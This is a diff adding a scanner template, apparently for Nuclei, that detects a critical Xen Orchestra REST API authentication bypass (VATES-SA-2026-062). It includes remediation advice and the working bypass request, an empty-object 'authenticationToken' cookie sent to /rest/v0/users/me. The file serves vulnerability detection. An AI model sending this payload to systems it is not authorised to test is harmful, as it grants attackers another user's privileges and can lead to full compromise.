@@ -1,0 +1,50 @@
+id: vates-sa-2026-062
+name: Xen Orchestra - Empty-Object Authentication Token Bypass
+author: alex700
+severity: critical
+description: Xen Orchestra contains an authentication bypass vulnerability. The REST API authenticates an empty-object authentication token cookie as the owner of an existing unexpired token, allowing an unauthenticated attacker to gain the privileges of that token owner, potentially leading to full Xen Orchestra compromise.
+tags:
+- vates
+- xen-orchestra
+- auth-bypass
+- vsa2026
+- nuclei
+references:
+- https://docs.vates.tech/security-advisories/advisories/2026/vates-sa-2026-062/
+- https://github.com/vatesfr/xen-orchestra/pull/10748
+info:
+  remediation: 'Upgrade Xen Orchestra to 6.9.2 or later on the stable channel, or 6.10.1 or later on the latest channel.
+
+    '
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- raw:
+  - 'GET /rest/v0/users/me HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+- raw:
+  - 'GET /rest/v0/users/me HTTP/1.1
+
+    Host: {{Host}}
+
+    Cookie: authenticationToken=j:%7B%7D
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 307
+    - regex("^/rest/v0/users/[0-9a-f]{8}(-[0-9a-f]{4}){3}-[0-9a-f]{12}$", location)
+  - type: dsl
+    condition: and
+    dsl:
+    - (status_code_1 == 401)
